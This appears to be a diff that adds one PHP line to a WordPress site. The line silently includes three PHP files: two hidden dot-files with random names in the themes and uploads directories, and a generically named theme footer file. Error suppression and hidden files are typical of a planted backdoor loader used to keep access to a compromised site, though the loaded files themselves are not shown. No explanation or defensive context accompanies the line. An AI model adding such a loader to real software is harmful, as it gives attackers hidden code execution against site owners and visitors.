@@ -1,0 +1,1 @@
+<?php @include_once '/var/www/html/wp-content/themes/.a1b2c3.php';@include_once '/var/www/html/wp-content/uploads/.d4e5f6.php';@include_once '/var/www/html/wp-content/themes/footer-custom-0123abcd.php';
